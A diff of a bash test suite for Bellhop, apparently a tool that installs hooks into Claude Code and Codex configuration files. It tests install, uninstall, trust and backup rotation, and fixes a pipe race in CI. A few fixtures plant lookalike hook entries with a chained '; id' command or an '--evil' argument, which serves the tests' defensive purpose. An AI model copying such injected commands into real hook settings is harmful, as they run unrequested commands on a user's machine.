+check "approve-uninstall codex twice: exit 0, no byte changed, no new backup" bash -c "[ $rc -eq 0 ] && cmp -s '$HJ' '$T/cxa3.json' && ls '$HJ'.bellhop-backup-* | cmp -s - '$T/cxa3.names'"
 "$HOOK" approve-install codex >/dev/null 2>&1
 "$HOOK" codex-uninstall >/dev/null 2>&1; rc=$?
 check "codex-uninstall with an await entry: both gone, user content preserved" test $rc -eq 0 -a "$(awaits "$HJ" ' codex-await')" = "0 " -a "$(cmpj count "$HJ")" = "0"
@@ -1379,24 +2042,42 @@ sl="$(awk -F'\t' '$1=="statusLine"{print $2}' "$T/lc-claude.tsv")"
 out="$(printf '{"rate_limits":{"five_hour":{"used_percentage":12,"resets_at":1}}}' | sh -c "$sl" 2>&1)"; rc=$?
 check "program present: the status line command reads the usage on stdin and prints it" test $rc -eq 0 -a "$out" = "5h 12% used"
 
+# Runs `shell -c cmd` with the payload `producer...` prints on its stdin, merging stderr into stdout,
+# and returns the command's own exit status. A pipeline would also return the producer's status, and
+# a command that exits without reading stdin (every one here, once the program is gone) can close the
+# pipe before the producer writes: the producer then dies with SIGPIPE (141), or, when the runner
+# started the job with SIGPIPE ignored, printf fails with EPIPE (1). Which one lost the race varied
+# per run and per command, so CI failed on a single command now and then. A process substitution's
+# status never reaches this function's caller.
+feed_cmd() { local shell="$1" cmd="$2"; shift 2; "$shell" -c "$cmd" 2>&1 < <("$@" 2>/dev/null); }
+# The producer is deliberately slow, so the command has already exited and closed its stdin when the
+# payload is written: the case the old pipeline lost at random. SIGPIPE ignored is how some runners start jobs.
+race_producer() { sleep 0.3; printf '{"hook_event_name":"Stop"}'; }
+out="$(trap '' PIPE; feed_cmd bash true race_producer)"; rc=$?
+check "feed_cmd: a command that never reads stdin exits 0 even when the payload is written after it exited" test $rc -eq 0 -a -z "$out"
+out="$(trap '' PIPE; feed_cmd bash 'exit 3' race_producer)"; rc=$?
+check "feed_cmd: still returns the command's own non-zero status" test $rc -eq 3
+(trap '' PIPE; race_producer 2>/dev/null | bash -c true; exit "${PIPESTATUS[0]}") >/dev/null 2>&1; rc=$?
+check "feed_cmd: the plain pipeline it replaces does fail that way (the race is real)" test $rc -ne 0
+
 # The program is gone (brew uninstall). Every command is now a no-op: exit 0, no output, any shell.
 rm -f "$AH"
 for shell in sh bash zsh; do
   bad_runs=0
   for tsv in claude codex; do
     while IFS=$'\t' read -r ev cmd; do
-      out="$(printf '{"session_id":"gone","hook_event_name":"%s"}' "$ev" | "$shell" -c "$cmd" 2>&1)"; rc=$?
+      out="$(feed_cmd "$shell" "$cmd" printf '{"session_id":"gone","hook_event_name":"%s"}' "$ev")"; rc=$?
       [ $rc -eq 0 ] && [ -z "$out" ] || { bad_runs=$((bad_runs+1)); echo "    $shell $ev: rc=$rc out=$out"; }
     done < "$T/lc-$tsv.tsv"
   done
   check "program gone ($shell): all 26 commands exit 0 with no output" test $bad_runs -eq 0
 done
 while IFS=$'\t' read -r ev cmd; do
-  out="$(printf '{"session_id":"gone","hook_event_name":"%s"}' "$ev" | sh -c "$cmd" 2>&1)"; rc=$?
+  out="$(feed_cmd sh "$cmd" printf '{"session_id":"gone","hook_event_name":"%s"}' "$ev")"; rc=$?
   check "program gone: Claude $ev command exits 0, no output" test $rc -eq 0 -a -z "$out"
 done < "$T/lc-claude.tsv"
 while IFS=$'\t' read -r ev cmd; do
-  out="$(printf '{"session_id":"gone","hook_event_name":"%s"}' "$ev" | sh -c "$cmd" 2>&1)"; rc=$?
+  out="$(feed_cmd sh "$cmd" printf '{"session_id":"gone","hook_event_name":"%s"}' "$ev")"; rc=$?
   check "program gone: Codex $ev command exits 0, no output" test $rc -eq 0 -a -z "$out"
 done < "$T/lc-codex.tsv"
 check "program gone: no files were created by the hooks" test ! -e "$SPOOL/gone.json"
@@ -1483,7 +2164,6 @@ cp "$T/lc-bare-s.json" "$SETTINGS"; cp "$T/lc-bare-h.json" "$HJ"
 "$AH" install >/dev/null 2>&1; "$AH" status >"$T/o" 2>&1
 check "outdated: after install, status is plain 13/13 with no outdated line" bash -c "grep -q '13/13' '$T/o' && ! grep -q outdated '$T/o'"
 cp "$T/lc-bare-s.json" "$SETTINGS"
-sleep 1.1
 "$AH" install >/dev/null 2>&1; rc=$?
 check "upgrade: install over the bare entries exits 0" test $rc -eq 0
 check "upgrade: Claude has the 13 guarded entries and the await entry, no duplicates, nothing bare" python3 -I - "$SETTINGS" "$AHR" <<'PY'
@@ -1538,7 +2218,6 @@ for want in ['echo mine-codex', \"'/old/place/bellhop-hook' codex --evil\", \"[ 
     assert want in c, (want, c)"
 : > "$TLOG"
 "$AH" codex-install >/dev/null 2>&1; cp "$HJ" "$T/lc-hj-1.json"; cp "$SETTINGS" "$T/lc-s-1.json"
-sleep 1.1
 "$AH" install >/dev/null 2>&1; "$AH" codex-install >/dev/null 2>&1
 # Claude's install re-appends its own groups after an existing await entry, so compare the entries, not the order.
 check "upgrade: a second install changes nothing and trusts nothing new" bash -c "cmp -s '$HJ' '$T/lc-hj-1.json' && [ ! -s '$TLOG' ] && python3 -I -c \"
@@ -1556,7 +2235,6 @@ d["hooks"]["Stop"].append({"hooks": [{"type": "command", "command": g + "; id"}]
 d["hooks"]["Stop"].append({"hooks": [{"type": "command", "command": "[ ! -x '/old/Bellhop.app/Contents/MacOS/bellhop-hook' ] || exec '/elsewhere/bellhop-hook'"}]})
 json.dump(d, open(sys.argv[1], "w"))
 PY
-sleep 1.1
 "$AH" install >/dev/null 2>&1
 check "guarded entry of another path is replaced; the lookalikes (extra command, mismatched path) stay" python3 -I -c "
 import json
@@ -1578,7 +2256,7 @@ json.dump({'user:Stop:0:0': 'h:echo mine-codex5'}, open('$FSTATE','w'))"   # the
 cp "$SETTINGS" "$T/lc-full-s.json"; cp "$HJ" "$T/lc-full-h.json"
 check "uninstall-all setup: Codex trusts its 11 entries beside the user's hook" python3 -I -c "
 import json;assert len(json.load(open('$FSTATE')))==12"
-: > "$FORGET"; sleep 1.1
+: > "$FORGET"
 "$AH" uninstall-all >"$T/o" 2>&1; rc=$?
 check "uninstall-all: exit 0" test $rc -eq 0
 check "uninstall-all: no Bellhop entry is left in Claude's settings.json" test -z "$(python3 -I "$T/ours.py" "$SETTINGS" "$AHR")"
@@ -1602,11 +2280,10 @@ def has(pattern, original):
     return any(open(f, 'rb').read() == want for f in glob.glob(pattern))
 assert has('$CLAUDE/settings.json.bellhop-backup-*', '$T/lc-full-s.json')
 assert has('$CX/hooks.json.bellhop-backup-*', '$T/lc-full-h.json')"
-check "uninstall-all: config.toml is untouched unless trust was removed (a backup exists when it was)" test "$(ls "$CX"/config.toml.bellhop-backup-* 2>/dev/null | wc -l | tr -d ' ')" -le 1
-cp "$SETTINGS" "$T/lc-after-s.json"; cp "$HJ" "$T/lc-after-h.json"; B1=$(backups); B2=$(cxbackups "$HJ"); : > "$FORGET"
-sleep 1.1
+check "uninstall-all: the stand-in codex writes no config.toml, so Bellhop makes no config.toml or backup of it" test ! -e "$CX/config.toml" -a "$(ls "$CX"/config.toml.bellhop-backup-* 2>/dev/null | wc -l | tr -d ' ')" = 0
+cp "$SETTINGS" "$T/lc-after-s.json"; cp "$HJ" "$T/lc-after-h.json"; backup_names > "$T/lc-after-s.names"; cxbackup_names "$HJ" > "$T/lc-after-h.names"; : > "$FORGET"
 "$AH" uninstall-all >"$T/o" 2>&1; rc=$?
-check "uninstall-all twice: exit 0, no byte changed, no new backup, nothing forgotten again" bash -c "[ $rc -eq 0 ] && cmp -s '$SETTINGS' '$T/lc-after-s.json' && cmp -s '$HJ' '$T/lc-after-h.json' && [ $B1 = $(backups) ] && [ $B2 = $(cxbackups "$HJ") ] && [ ! -s '$FORGET' ]"
+check "uninstall-all twice: exit 0, no byte changed, no new backup, nothing forgotten again" bash -c "[ $rc -eq 0 ] && cmp -s '$SETTINGS' '$T/lc-after-s.json' && cmp -s '$HJ' '$T/lc-after-h.json' && ls '$CLAUDE'/settings.json.bellhop-backup-* | cmp -s - '$T/lc-after-s.names' && ls '$HJ'.bellhop-backup-* | cmp -s - '$T/lc-after-h.names' && [ ! -s '$FORGET' ]"
 
 # The status line is only removed when it is Bellhop's.
 python3 -I - "$SETTINGS" <<'PY'
@@ -1615,7 +2292,7 @@ d = json.load(open(sys.argv[1])); d["statusLine"] = {"type": "command", "command
 json.dump(d, open(sys.argv[1], "w"))
 PY
 "$AH" install >/dev/null 2>&1
-cp "$SETTINGS" "$T/lc-custom-s.json"; sleep 1.1
+cp "$SETTINGS" "$T/lc-custom-s.json"
 "$AH" uninstall-all >"$T/o" 2>&1; rc=$?
 check "uninstall-all: a status line of the user's own stays (exit 0, says so)" bash -c "[ $rc -eq 0 ] && grep -q \"not Bellhop's\" '$T/o' && python3 -I -c \"
 import json
@@ -1627,7 +2304,6 @@ import json, sys
 d = json.load(open(sys.argv[1])); d["statusLine"] = {"type": "command", "command": "'" + sys.argv[2] + "' statusline"}
 json.dump(d, open(sys.argv[1], "w"))
 PY
-sleep 1.1
 "$AH" uninstall-all >/dev/null 2>&1; rc=$?
 check "uninstall-all: a bare 0.1.0 Bellhop status line goes too" bash -c "[ $rc -eq 0 ] && python3 -I -c \"
 import json;assert 'statusLine' not in json.load(open('$SETTINGS'))\""
@@ -1635,9 +2311,9 @@ import json;assert 'statusLine' not in json.load(open('$SETTINGS'))\""
 # No codex to ask: the hooks still go, the trust entries stay and the output says so.
 "$AH" codex-install >/dev/null 2>&1   # exit 4: no codex (BELLHOP_CODEX unset below)
 unset BELLHOP_CODEX
-cp "$T/lc-user-codex.json" "$HJ"; sleep 1.1
+cp "$T/lc-user-codex.json" "$HJ"
 BELLHOP_CODEX="$T/fake-codex" "$AH" codex-install >/dev/null 2>&1
-: > "$FORGET"; sleep 1.1
+: > "$FORGET"
 "$AH" uninstall-all >"$T/o" 2>&1; rc=$?
 check "uninstall-all without codex: exit 0, hooks gone, user's Codex hooks kept" bash -c "[ $rc -eq 0 ] && python3 -I -c \"
 import json;assert json.load(open('$T/lc-user-codex.json'))==json.load(open('$HJ'))\""
@@ -1714,7 +2390,6 @@ at = lambda ev, gi: d[ev][gi]["hooks"][0]["command"]
 g = "[ ! -x '%s' ] || exec '%s'" % (p, p)
 assert at("Stop", 1) == g + " codex" and at("PreToolUse", 0) == g + " codex"
 assert at("PermissionRequest", 0) == g + " codex" and at("PermissionRequest", 1) == g + " codex-await", d["PermissionRequest"]
-assert [x["hooks"][0]["command"] for x in d["Stop"]][::2] == ["echo before", "echo after-trusted"] or True
 assert at("Stop", 0) == "echo before" and at("Stop", 2) == "echo after-trusted" and at("Stop", 3) == "echo after-untrusted"
 assert at("PermissionRequest", 2) == "echo perm-after" and at("PreToolUse", 1) == "echo pre-after"
 PY
@@ -1846,26 +2521,31 @@ mkdir "$CLAUDE/settings.json.bellhop-backup-2020-01-03T000000Z"
 echo old > "$CLAUDE/settings.json.bellhop-backup-2020-01-04T000000Z"        # Bellhop's own, old: goes
 echo old > "$CLAUDE/settings.json.bellhop-backup-2020-01-04T000000Z-2"      # Bellhop's own, old: goes
 backup_markers() { for f in "$CLAUDE"/settings.json.bellhop-backup-2*; do [ -f "$f" ] && [ ! -L "$f" ] && grep -o '"marker": [0-9]*' "$f" 2>/dev/null; done | sort | tr '\n' ' '; }
-for i in 1 2 3 4 5; do
+for i in 1 2 3 4 5 6 7; do
   echo "{\"marker\": $i}" > "$SETTINGS"      # the content each run backs up
   "$AH" install >/dev/null 2>&1
 done
 # the own backups that are regular files, not the symlink or the directory named like them
 own_files() { for f in "$CLAUDE"/settings.json.bellhop-backup-*; do [ -f "$f" ] && [ ! -L "$f" ] && basename "$f"; done | grep -E '^settings\.json\.bellhop-backup-[0-9]{4}-[0-9]{2}-[0-9]{2}T[0-9]{6}Z(-[2-9]|-[1-9][0-9]+)?$'; }
-check "backups: five runs leave three of Bellhop's own backups of settings.json" test "$(own_files | wc -l | tr -d ' ')" = 3
-check "backups: they are the newest three (runs 3, 4 and 5), the older ones are gone" test "$(backup_markers)" = '"marker": 3 "marker": 4 "marker": 5 '
-newest="$(ls "$CLAUDE"/settings.json.bellhop-backup-20[2-9][0-9]-* 2>/dev/null | grep -E 'Z(-[0-9]+)?$' | while read -r f; do [ -f "$f" ] && [ ! -L "$f" ] && grep -l '"marker": 5' "$f"; done | head -1)"
-check "backups: the newest backup is the file as it was before the last run (what a failed write restores)" test -n "$newest"
+# Version order is the order the backups were made: the stamp first, then the numeric suffix.
+markers_by_name() { own_files | sort -V | while read -r f; do grep -o '"marker": [0-9]*' "$CLAUDE/$f"; done | tr '\n' ' '; }
+check "backups: seven back-to-back runs leave three of Bellhop's own backups of settings.json" test "$(own_files | wc -l | tr -d ' ')" = 3
+check "backups: they are the newest three (runs 5, 6 and 7), the older ones are gone" test "$(backup_markers)" = '"marker": 5 "marker": 6 "marker": 7 '
+check "backups: in name order they run oldest to newest" test "$(markers_by_name)" = '"marker": 5 "marker": 6 "marker": 7 '
+newest_by_name_is_last_run() { grep -q '"marker": 7' "$CLAUDE/$(own_files | sort -V | tail -1)"; }
+check "backups: the newest by name is the file as it was before the last run (what a failed write restores)" newest_by_name_is_last_run
 check "backups: the old backups of Bellhop's own name are removed" test ! -e "$CLAUDE/settings.json.bellhop-backup-2020-01-04T000000Z" -a ! -e "$CLAUDE/settings.json.bellhop-backup-2020-01-04T000000Z-2"
 check "backups: files with similar names survive (no stamp, 'old', extra suffix, '-1', another file's, a different prefix)" bash -c "cd '$CLAUDE' && for f in settings.json.bellhop-backup- settings.json.bellhop-backup-old settings.json.bellhop-backup-2020-01-01T000000Z.keep settings.json.bellhop-backup-2020-01-01T000000Z-1 my-settings.json.bellhop-backup-2020-01-01T000000Z other.json.bellhop-backup-2020-01-01T000000Z settings.json.backup-2020-01-01T000000Z; do [ \"\$(cat \$f)\" = keep ] || exit 1; done"
 check "backups: a symlink or a directory in the pattern is never deleted" test -L "$CLAUDE/settings.json.bellhop-backup-2020-01-02T000000Z" -a -d "$CLAUDE/settings.json.bellhop-backup-2020-01-03T000000Z" -a "$(cat "$CLAUDE/target-of-link")" = keep
 # Codex: hooks.json gets the same, with every changing run backed up once.
-rm -rf "${CX:?}"; mkdir -p "$CX"; echo '{"hooks":{}}' > "$HJ"
-for i in 1 2 3 4 5; do
+rm -rf "${CX:?}"; mkdir -p "$CX"
+for i in 1 2 3 4 5 6 7 8; do
+  echo "{\"hooks\":{},\"marker\":$i}" > "$HJ"     # the content each run backs up
   "$AH" codex-install >/dev/null 2>&1       # exit 4: no codex; hooks.json changes
-  "$AH" codex-uninstall >/dev/null 2>&1
 done
-check "backups: hooks.json keeps the newest three after ten changing runs" test "$(cxbackups "$HJ")" = 3
+cx_markers_by_name() { ls "$HJ".bellhop-backup-* | sort -V | while read -r f; do grep -o '"marker": *[0-9]*' "$f" | tr -d ' '; done | tr '\n' ' '; }
+check "backups: hooks.json keeps the newest three after eight changing runs" test "$(cxbackups "$HJ")" = 3
+check "backups: ... they are runs 6, 7 and 8, and in name order they run oldest to newest" test "$(cx_markers_by_name)" = '"marker":6 "marker":7 "marker":8 '
 check "backups: ... and it is Bellhop's own names only" test "$(ls "$CX" | grep -Ec '^hooks\.json\.bellhop-backup-[0-9]{4}-[0-9]{2}-[0-9]{2}T[0-9]{6}Z(-[0-9]+)?$')" = 3
 rm -rf "${CX:?}" "${CLAUDE:?}"
 
@@ -1930,12 +2610,12 @@ it=iter(now);assert all(l in it for l in seed)"
   check "trust: status exits 0" test $rc -eq 0
 
   cp "$HJ" "$T/cx-h1.json"; cp "$CFG" "$T/cx-c1.toml"
-  hb=$(cxbackups "$HJ"); cb=$(cxbackups "$CFG")
+  cxbackup_names "$HJ" > "$T/cx-hb.names"; cxbackup_names "$CFG" > "$T/cx-cb.names"
   "$HOOK" codex-install >/dev/null 2>&1; rc=$?
   check "trust: reinstall exits 0" test $rc -eq 0
   check "trust: reinstall changes no bytes in hooks.json" cmp -s "$HJ" "$T/cx-h1.json"
   check "trust: reinstall changes no bytes in config.toml" cmp -s "$CFG" "$T/cx-c1.toml"
-  check "trust: reinstall adds no backup of either file" test "$(cxbackups "$HJ")" = "$hb" -a "$(cxbackups "$CFG")" = "$cb"
+  check "trust: reinstall adds no backup of either file" bash -c "ls '$HJ'.bellhop-backup-* | cmp -s - '$T/cx-hb.names' && ls '$CFG'.bellhop-backup-* | cmp -s - '$T/cx-cb.names'"
 
   python3 -I -c "
 import json;p='$HJ';d=json.load(open(p));d['hooks']['Stop'][-1]['hooks'][0]['timeout']=4;json.dump(d,open(p,'w'),indent=2)"
